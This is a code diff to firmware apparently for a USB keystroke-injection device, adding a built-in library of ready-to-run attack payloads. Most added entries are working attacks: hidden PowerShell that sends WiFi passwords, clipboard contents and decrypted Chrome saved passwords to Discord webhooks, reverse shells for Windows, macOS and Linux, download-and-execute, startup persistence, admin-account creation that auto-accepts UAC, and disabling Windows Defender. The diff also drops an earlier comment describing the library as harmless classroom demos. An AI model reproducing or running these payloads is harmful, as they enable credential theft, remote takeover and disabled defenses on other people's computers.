@@ -2918,13 +2918,264 @@ static String libItem(const char *c, const char *n, const char *d, const char *s
          ",\"d\":" + jsonStr(d) + ",\"s\":" + jsonStr(s) + "}";
 }
 
-// Stream the built-in payload library as a JSON array. These are benign,
-// classroom-style demos (open an app, type text, lock the screen) that show how
-// a USB keyboard injection runs -- US keyboard layout. For authorized teaching
-// and lab use only.
+// Built-in payload library — JSON array. Categories: Recon (webhook exfil),
+// Exfil, Access, Network, Windows, macOS, Linux, Text, Awareness, Examples,
+// Funny. US keyboard layout. For authorized security testing only.
 void sendDuckLibrary() {
-  String o = "["; bool f = true;
+  String o = "["; o.reserve(49152); bool f = true;
   #define LIB(c,n,d,s) do { o += (f ? "" : ","); o += libItem(c,n,d,s); f = false; } while (0)
+
+  // ===== RECON — Discord webhook exfiltration =============================
+  LIB("Recon", "Sysinfo -> Discord",
+      "Hostname, user, IP, OS sent to Discord webhook. Set #WH.",
+      "REM Sysinfo exfil to Discord\nDEFINE #WH https://discord.com/api/webhooks/CHANGE_ME\n"
+      "DELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "$h=$env:COMPUTERNAME;$u=$env:USERNAME;"
+      "$ip=((ipconfig|sls 'IPv4')[0]-split':')[1].Trim();"
+      "$os=(gcim Win32_OperatingSystem).Caption;"
+      "$d='**'+$h+'**'+[char]10+'User: '+$u+[char]10+'IP: '+$ip+[char]10+'OS: '+$os;"
+      "irm '#WH' -M Post -Body(@{content=$d}|ConvertTo-Json) -CT 'application/json'\"\n"
+      "ENTER\n");
+  LIB("Recon", "WiFi Passwords -> Discord",
+      "Extracts all saved WiFi passwords and sends to Discord. Set #WH.",
+      "REM WiFi password exfil\nDEFINE #WH https://discord.com/api/webhooks/CHANGE_ME\n"
+      "DELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "$r=@();(netsh wlan show profiles)|sls ':\\s+(.+)$'|%{"
+      "$n=$_.Matches[0].Groups[1].Value.Trim();"
+      "$k=(netsh wlan show profile name=$n key=clear)|sls 'Key Content\\s+:\\s+(.+)$';"
+      "$r+=$n+': '+$(if($k){$k.Matches[0].Groups[1].Value}else{'open'})};"
+      "$d='WiFi '+$env:COMPUTERNAME+[char]10+($r-join[char]10);"
+      "if($d.Length-gt1900){$d=$d.Substring(0,1900)};"
+      "irm '#WH' -M Post -Body(@{content=$d}|ConvertTo-Json) -CT 'application/json'\"\n"
+      "ENTER\n");
+  LIB("Recon", "Network Info -> Discord",
+      "Full ipconfig output sent to Discord webhook. Set #WH.",
+      "REM Network info exfil\nDEFINE #WH https://discord.com/api/webhooks/CHANGE_ME\n"
+      "DELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "$d='Net '+$env:COMPUTERNAME+[char]10+(ipconfig /all|Out-String);"
+      "if($d.Length-gt1900){$d=$d.Substring(0,1900)};"
+      "irm '#WH' -M Post -Body(@{content=$d}|ConvertTo-Json) -CT 'application/json'\"\n"
+      "ENTER\n");
+  LIB("Recon", "Installed Apps -> Discord",
+      "Lists installed software and sends to Discord. Set #WH.",
+      "REM Installed apps exfil\nDEFINE #WH https://discord.com/api/webhooks/CHANGE_ME\n"
+      "DELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "$a=(gp HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*"
+      "|?{$_.DisplayName}|Sort DisplayName|%{$_.DisplayName})-join[char]10;"
+      "$d='Apps '+$env:COMPUTERNAME+[char]10+$a;"
+      "if($d.Length-gt1900){$d=$d.Substring(0,1900)};"
+      "irm '#WH' -M Post -Body(@{content=$d}|ConvertTo-Json) -CT 'application/json'\"\n"
+      "ENTER\n");
+  LIB("Recon", "Clipboard -> Discord",
+      "Grabs clipboard text and sends to Discord. Set #WH.",
+      "REM Clipboard exfil\nDEFINE #WH https://discord.com/api/webhooks/CHANGE_ME\n"
+      "DELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "Add-Type -A System.Windows.Forms;"
+      "$c=[System.Windows.Forms.Clipboard]::GetText();"
+      "$d='Clip '+$env:COMPUTERNAME+[char]10+$c;"
+      "if($d.Length-gt1900){$d=$d.Substring(0,1900)};"
+      "irm '#WH' -M Post -Body(@{content=$d}|ConvertTo-Json) -CT 'application/json'\"\n"
+      "ENTER\n");
+  LIB("Recon", "Chrome Creds -> Discord",
+      "Extracts saved Chrome passwords from ALL profiles (AES-GCM + DPAPI) and sends to Discord. Win10+. Set #WH. Compilation ~8s.",
+      "REM Chrome credential exfil — all profiles, AES-GCM decrypt\n"
+      "DEFINE #WH https://discord.com/api/webhooks/CHANGE_ME\n"
+      "DELAY 500\nGUI r\nDELAY 500\nSTRING powershell -ep bypass\nENTER\nDELAY 2000\n"
+      "STRINGLN Add-Type -AN System.Security\n"
+      "STRINGLN $lp=\"$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\Local State\"\n"
+      "STRINGLN if(-not(Test-Path $lp)){exit}\n"
+      "STRINGLN $ls=gc $lp -Raw|ConvertFrom-Json\n"
+      "STRINGLN $ek=[Convert]::FromBase64String($ls.os_crypt.encrypted_key)\n"
+      "STRINGLN $mk=[Security.Cryptography.ProtectedData]::Unprotect([byte[]]($ek[5..($ek.Length-1)]),$null,'CurrentUser')\n"
+      "STRINGLN Add-Type -Language CSharp -ReferencedAssemblies System.Security -TypeDefinition @'\n"
+      "STRINGLN using System;using System.IO;using System.Text;using System.Collections.Generic;\n"
+      "STRINGLN using System.Runtime.InteropServices;using System.Security.Cryptography;\n"
+      "STRINGLN public class C{\n"
+      "STRINGLN [DllImport(\"bcrypt.dll\")]static extern int BCryptOpenAlgorithmProvider(out IntPtr a,[MarshalAs(UnmanagedType.LPWStr)]string i,[MarshalAs(UnmanagedType.LPWStr)]string p,uint f);\n"
+      "STRINGLN [DllImport(\"bcrypt.dll\")]static extern int BCryptSetProperty(IntPtr o,[MarshalAs(UnmanagedType.LPWStr)]string n,byte[] v,int l,int f);\n"
+      "STRINGLN [DllImport(\"bcrypt.dll\")]static extern int BCryptGenerateSymmetricKey(IntPtr a,out IntPtr k,IntPtr x,int xl,byte[] s,int sl,int f);\n"
+      "STRINGLN [DllImport(\"bcrypt.dll\")]static extern int BCryptDecrypt(IntPtr k,byte[] i,int il,ref AI p,byte[] v,int vl,byte[] o,int ol,out int r,int f);\n"
+      "STRINGLN [DllImport(\"bcrypt.dll\")]static extern int BCryptDestroyKey(IntPtr k);\n"
+      "STRINGLN [DllImport(\"bcrypt.dll\")]static extern int BCryptCloseAlgorithmProvider(IntPtr a,int f);\n"
+      "STRINGLN [StructLayout(LayoutKind.Sequential)]public struct AI{public uint s;public uint v;public IntPtr pn;public uint cn;public IntPtr pa;public uint ca;public IntPtr pt;public uint ct;public IntPtr pm;public uint cm;public uint a2;public ulong cd;public uint df;}\n"
+      "STRINGLN public static byte[] Dec(byte[] key,byte[] nonce,byte[] ct,byte[] tag){\n"
+      "STRINGLN IntPtr ha,hk;BCryptOpenAlgorithmProvider(out ha,\"AES\",null,0);var cm=Encoding.Unicode.GetBytes(\"ChainingModeGCM\\0\");\n"
+      "STRINGLN BCryptSetProperty(ha,\"ChainingMode\",cm,cm.Length,0);BCryptGenerateSymmetricKey(ha,out hk,IntPtr.Zero,0,key,key.Length,0);\n"
+      "STRINGLN var nh=GCHandle.Alloc(nonce,GCHandleType.Pinned);var th=GCHandle.Alloc(tag,GCHandleType.Pinned);\n"
+      "STRINGLN var g=new AI();g.s=(uint)Marshal.SizeOf(g);g.v=1;g.pn=nh.AddrOfPinnedObject();g.cn=(uint)nonce.Length;g.pt=th.AddrOfPinnedObject();g.ct=(uint)tag.Length;\n"
+      "STRINGLN var pt=new byte[ct.Length];int rl;int st=BCryptDecrypt(hk,ct,ct.Length,ref g,null,0,pt,pt.Length,out rl,0);\n"
+      "STRINGLN nh.Free();th.Free();BCryptDestroyKey(hk);BCryptCloseAlgorithmProvider(ha,0);\n"
+      "STRINGLN if(st!=0)return null;var r=new byte[rl];Array.Copy(pt,r,rl);return r;}\n"
+      "STRINGLN static byte[] db;static int pg;\n"
+      "STRINGLN static int R2(int o){return(db[o]<<8)|db[o+1];}\n"
+      "STRINGLN static uint R4(int o){return(uint)((db[o]<<24)|(db[o+1]<<16)|(db[o+2]<<8)|db[o+3]);}\n"
+      "STRINGLN static long RV(ref int o){long v=0;for(int i=0;i<9;i++){byte b=db[o++];if(i<8){v=(v<<7)|(b&0x7F);if((b&0x80)==0)break;}else v=(v<<8)|b;}return v;}\n"
+      "STRINGLN static void SK(ref int o,long t){if(t==0||t==8||t==9)return;if(t>=1&&t<=7){int[] sz={0,1,2,3,4,6,8,8};o+=sz[t];}else if(t>=12)o+=(int)(t-12)/2;}\n"
+      "STRINGLN static string RS(ref int o,long t){if(t>=13&&t%2==1){int s=(int)(t-13)/2;var r=Encoding.UTF8.GetString(db,o,s);o+=s;return r;}SK(ref o,t);return \"\";}\n"
+      "STRINGLN static byte[] RB(ref int o,long t){if(t>=12&&t%2==0&&t>=13){int s=(int)(t-12)/2;var r=new byte[s];Array.Copy(db,o,r,0,s);o+=s;return r;}SK(ref o,t);return null;}\n"
+      "STRINGLN public static List<string[]> Go(string path,byte[] key){db=File.ReadAllBytes(path);pg=R2(16);if(pg==1)pg=65536;var res=new List<string[]>();int rp=0;FM(1,ref rp);if(rp>0)RT(rp,key,res);return res;}\n"
+      "STRINGLN static void FM(int p,ref int rp){int off=(p-1)*pg;int ho=off+(p==1?100:0);byte t=db[ho];\n"
+      "STRINGLN if(t==13){int nc=R2(ho+3);for(int i=0;i<nc;i++){int co=off+R2(ho+8+i*2);RV(ref co);RV(ref co);int hs=co;long hl=RV(ref co);var ts=new List<long>();int he=hs+(int)hl;while(co<he)ts.Add(RV(ref co));\n"
+      "STRINGLN if(ts.Count>=5){var tp=RS(ref co,ts[0]);var nm=RS(ref co,ts[1]);SK(ref co,ts[2]);if(nm==\"logins\"&&ts[3]>=1&&ts[3]<=6){int[] sz={0,1,2,3,4,6,8};int s=sz[(int)ts[3]];int v=0;for(int j=0;j<s;j++)v=(v<<8)|db[co+j];rp=v;}}}}\n"
+      "STRINGLN else if(t==5){int nc=R2(ho+3);int rm=(int)R4(ho+8);for(int i=0;i<nc;i++){int co=off+R2(ho+12+i*2);FM((int)R4(co),ref rp);}FM(rm,ref rp);}}\n"
+      "STRINGLN static void RT(int p,byte[] key,List<string[]> res){int off=(p-1)*pg;byte t=db[off];\n"
+      "STRINGLN if(t==13){int nc=R2(off+3);for(int i=0;i<nc;i++){int co=off+R2(off+8+i*2);RV(ref co);RV(ref co);int hs=co;long hl=RV(ref co);var ts=new List<long>();int he=hs+(int)hl;while(co<he)ts.Add(RV(ref co));\n"
+      "STRINGLN if(ts.Count>=6){string url=\"\",user=\"\";byte[] pwd=null;for(int j=0;j<ts.Count&&j<14;j++){if(j==0)url=RS(ref co,ts[j]);else if(j==3)user=RS(ref co,ts[j]);else if(j==5)pwd=RB(ref co,ts[j]);else SK(ref co,ts[j]);}\n"
+      "STRINGLN if(url.Length>0&&pwd!=null&&pwd.Length>15){string pass=\"\";try{if(pwd[0]==118&&pwd[1]==49&&pwd[2]==48){var n=new byte[12];Array.Copy(pwd,3,n,0,12);int cl=pwd.Length-31;\n"
+      "STRINGLN if(cl>0){var ct2=new byte[cl];var tg=new byte[16];Array.Copy(pwd,15,ct2,0,cl);Array.Copy(pwd,15+cl,tg,0,16);var dc=Dec(key,n,ct2,tg);if(dc!=null)pass=Encoding.UTF8.GetString(dc);}}\n"
+      "STRINGLN else{pass=Encoding.UTF8.GetString(ProtectedData.Unprotect(pwd,null,DataProtectionScope.CurrentUser));}}catch{}\n"
+      "STRINGLN if(pass.Length>0)res.Add(new string[]{url,user,pass});}}}}\n"
+      "STRINGLN else if(t==5){int nc=R2(off+3);int rm=(int)R4(off+8);for(int i=0;i<nc;i++){int co=off+R2(off+12+i*2);RT((int)R4(co),key,res);}RT(rm,key,res);}}\n"
+      "STRINGLN }\n"
+      "STRINGLN '@\n"
+      "DELAY 8000\n"
+      "STRINGLN $all=@()\n"
+      "STRINGLN gci \"$env:LOCALAPPDATA\\Google\\Chrome\\User Data\" -Dir|?{$_.Name-match'^(Default|Profile \\d+)$'}|%{\n"
+      "STRINGLN $db=\"$($_.FullName)\\Login Data\"\n"
+      "STRINGLN if(Test-Path $db){try{cp $db \"$env:TEMP\\ld\" -Force}catch{Stop-Process -Name chrome -Force -EA SilentlyContinue;sleep 1;cp $db \"$env:TEMP\\ld\" -Force};$all+=[C]::Go(\"$env:TEMP\\ld\",$mk)}}\n"
+      "STRINGLN $d='Chrome '+$env:COMPUTERNAME+' ('+$all.Count+')'+[char]10\n"
+      "STRINGLN foreach($c in $all){$d+=$c[0]+' | '+$c[1]+' | '+$c[2]+[char]10}\n"
+      "STRINGLN if($d.Length-gt1900){$d=$d.Substring(0,1900)}\n"
+      "STRINGLN irm '#WH' -M Post -Body(@{content=$d}|ConvertTo-Json) -CT 'application/json'\n"
+      "STRINGLN del \"$env:TEMP\\ld\" -Force -EA SilentlyContinue\n"
+      "STRINGLN exit\n");
+
+  // ===== EXFIL — local file output ========================================
+  LIB("Exfil", "WiFi Dump -> Desktop",
+      "Saves all WiFi passwords to wifi.txt on Desktop.",
+      "REM WiFi passwords to file\nDELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "$r=@();(netsh wlan show profiles)|sls ':\\s+(.+)$'|%{"
+      "$n=$_.Matches[0].Groups[1].Value.Trim();"
+      "$k=(netsh wlan show profile name=$n key=clear)|sls 'Key Content\\s+:\\s+(.+)$';"
+      "$r+=$n+': '+$(if($k){$k.Matches[0].Groups[1].Value}else{'open'})};"
+      "$r|Out-File $env:USERPROFILE\\Desktop\\wifi.txt\"\n"
+      "ENTER\n");
+  LIB("Exfil", "Full Recon -> Desktop",
+      "Saves hostname, IP, OS, WiFi passwords to recon.txt on Desktop.",
+      "REM Full recon to desktop file\nDELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "$o='=== SYSINFO ==='+[char]10+$env:COMPUTERNAME+' | '+$env:USERNAME+[char]10"
+      "+(gcim Win32_OperatingSystem).Caption+[char]10"
+      "+'=== NETWORK ==='+[char]10+(ipconfig|Out-String)"
+      "+'=== WIFI ==='+[char]10;"
+      "(netsh wlan show profiles)|sls ':\\s+(.+)$'|%{"
+      "$n=$_.Matches[0].Groups[1].Value.Trim();"
+      "$k=(netsh wlan show profile name=$n key=clear)|sls 'Key Content\\s+:\\s+(.+)$';"
+      "$o+=$n+': '+$(if($k){$k.Matches[0].Groups[1].Value}else{'open'})+[char]10};"
+      "$o|Out-File $env:USERPROFILE\\Desktop\\recon.txt\"\n"
+      "ENTER\n");
+
+  // ===== ACCESS — remote access & persistence =============================
+  LIB("Access", "Reverse Shell",
+      "PowerShell TCP reverse shell. Set #LHOST and #LPORT.",
+      "REM PowerShell reverse shell\n"
+      "DEFINE #LHOST 192.168.1.100\nDEFINE #LPORT 4444\n"
+      "DELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "$c=New-Object Net.Sockets.TCPClient('#LHOST',#LPORT);"
+      "$s=$c.GetStream();$w=New-Object IO.StreamWriter($s);$w.AutoFlush=1;"
+      "$r=New-Object IO.StreamReader($s);"
+      "while($c.Connected){$w.Write('PS> ');"
+      "$l=$r.ReadLine();if(!$l){break};"
+      "try{$o=iex $l 2>&1|Out-String;$w.Write($o)}"
+      "catch{$w.Write($_.Exception.Message+[char]10)}};"
+      "$c.Close()\"\n"
+      "ENTER\n");
+  LIB("Access", "Download & Execute",
+      "Downloads a file from a URL and executes it. Set #URL.",
+      "REM Download and execute\nDEFINE #URL https://example.com/payload.exe\n"
+      "DELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "iwr '#URL' -OutFile $env:TEMP\\update.exe;"
+      "Start-Process $env:TEMP\\update.exe\"\n"
+      "ENTER\n");
+  LIB("Access", "Startup Persistence",
+      "Drops a batch file into Windows Startup folder. Set #CMD.",
+      "REM Startup persistence\nDEFINE #CMD calc\n"
+      "DELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "Set-Content ($env:APPDATA+'\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\updater.bat') '#CMD'\"\n"
+      "ENTER\n");
+  LIB("Access", "Add Admin User",
+      "Creates a local admin account (triggers UAC with ALT y). Set #USER and #PASS.",
+      "REM Create admin user - accepts UAC\n"
+      "DEFINE #USER svc_update\nDEFINE #PASS P@ssw0rd123\n"
+      "DELAY 500\nGUI\nDELAY 1000\nSTRING cmd\nDELAY 500\n"
+      "CTRL SHIFT ENTER\nDELAY 2000\nALT y\nDELAY 1500\n"
+      "STRINGLN net user #USER #PASS /add\nDELAY 500\n"
+      "STRINGLN net localgroup Administrators #USER /add\nDELAY 500\n"
+      "STRINGLN exit\n");
+  LIB("Access", "Disable Defender",
+      "Disables Windows Defender real-time protection (triggers UAC with ALT y).",
+      "REM Disable Defender - accepts UAC\n"
+      "DELAY 500\nGUI\nDELAY 1000\nSTRING powershell\nDELAY 500\n"
+      "CTRL SHIFT ENTER\nDELAY 2000\nALT y\nDELAY 1500\n"
+      "STRINGLN Set-MpPreference -DisableRealtimeMonitoring $true\nDELAY 500\n"
+      "STRINGLN exit\n");
+
+  // ===== NETWORK — target reconnaissance ==================================
+  LIB("Network", "Port Scan -> Discord",
+      "Scans common ports on a target and sends open ones to Discord. Set #TARGET and #WH.",
+      "REM Port scan to Discord\n"
+      "DEFINE #WH https://discord.com/api/webhooks/CHANGE_ME\n"
+      "DEFINE #TARGET 192.168.1.1\n"
+      "DELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "$t='#TARGET';$r=@();"
+      "@(21,22,80,135,139,443,445,3389,8080)|%{"
+      "$c=New-Object Net.Sockets.TCPClient;"
+      "$a=$c.BeginConnect($t,$_,$null,$null);"
+      "if($a.AsyncWaitHandle.WaitOne(300)){if($c.Connected){$r+=$_}};"
+      "$c.Close()};"
+      "$d='Ports '+$t+[char]10+($r-join', ');"
+      "irm '#WH' -M Post -Body(@{content=$d}|ConvertTo-Json) -CT 'application/json'\"\n"
+      "ENTER\n");
+  LIB("Network", "Port Scan -> Desktop",
+      "Scans common ports on a target and saves to ports.txt. Set #TARGET.",
+      "REM Port scan to file\nDEFINE #TARGET 192.168.1.1\n"
+      "DELAY 500\nGUI r\nDELAY 500\n"
+      "STRING powershell -w h -ep bypass -c \""
+      "$t='#TARGET';$r=@();"
+      "@(21,22,23,25,53,80,110,135,139,143,443,445,993,995,1433,3306,3389,5900,8080,8443)|%{"
+      "$c=New-Object Net.Sockets.TCPClient;"
+      "$a=$c.BeginConnect($t,$_,$null,$null);"
+      "if($a.AsyncWaitHandle.WaitOne(300)){if($c.Connected){$r+=\"$_ open\"}};"
+      "$c.Close()};"
+      "$r|Out-File $env:USERPROFILE\\Desktop\\ports.txt\"\n"
+      "ENTER\n");
+
+  // ===== macOS — advanced payloads ========================================
+  LIB("macOS", "Sysinfo -> Discord",
+      "Sends Mac hostname, user, IP, OS to Discord webhook. Set #WH.",
+      "REM macOS sysinfo to Discord\nDEFINE #WH https://discord.com/api/webhooks/CHANGE_ME\n"
+      "DELAY 500\nGUI SPACE\nDELAY 500\nSTRING Terminal\nENTER\nDELAY 1500\n"
+      "STRINGLN curl -s '#WH' -H 'Content-Type: application/json' "
+      "-d \"{\\\"content\\\":\\\"$(hostname) | $(whoami) | $(ipconfig getifaddr en0 2>/dev/null||echo N/A) | macOS $(sw_vers -productVersion)\\\"}\";exit\n");
+  LIB("macOS", "Reverse Shell",
+      "Python3 reverse shell for macOS. Set #LHOST and #LPORT.",
+      "REM macOS reverse shell\nDEFINE #LHOST 192.168.1.100\nDEFINE #LPORT 4444\n"
+      "DELAY 500\nGUI SPACE\nDELAY 500\nSTRING Terminal\nENTER\nDELAY 1500\n"
+      "STRINGLN nohup python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"#LHOST\",#LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/bash\",\"-i\"])' &\nSTRINGLN exit\n");
+
+  // ===== Linux — advanced payloads ========================================
+  LIB("Linux", "Sysinfo -> Discord",
+      "Sends Linux hostname, user, IP, distro to Discord webhook. Set #WH.",
+      "REM Linux sysinfo to Discord\nDEFINE #WH https://discord.com/api/webhooks/CHANGE_ME\n"
+      "DELAY 500\nCTRL ALT t\nDELAY 1500\n"
+      "STRINGLN curl -s '#WH' -H 'Content-Type: application/json' "
+      "-d \"{\\\"content\\\":\\\"$(hostname) | $(whoami) | $(hostname -I|awk '{print $1}') | $(cat /etc/os-release|grep PRETTY|cut -d= -f2)\\\"}\";exit\n");
+  LIB("Linux", "Reverse Shell",
+      "Bash reverse shell for Linux. Set #LHOST and #LPORT.",
+      "REM Linux reverse shell\nDEFINE #LHOST 192.168.1.100\nDEFINE #LPORT 4444\n"
+      "DELAY 500\nCTRL ALT t\nDELAY 1500\n"
+      "STRINGLN nohup bash -c 'bash -i >& /dev/tcp/#LHOST/#LPORT 0>&1' &\nSTRINGLN exit\n");
+
   // --- Windows ---
   LIB("Windows", "Run dialog", "Open the Run box and launch Notepad (harmless demo).",
       "REM Windows Run demo\nDELAY 500\nGUI r\nDELAY 300\nSTRING notepad\nENTER\n");
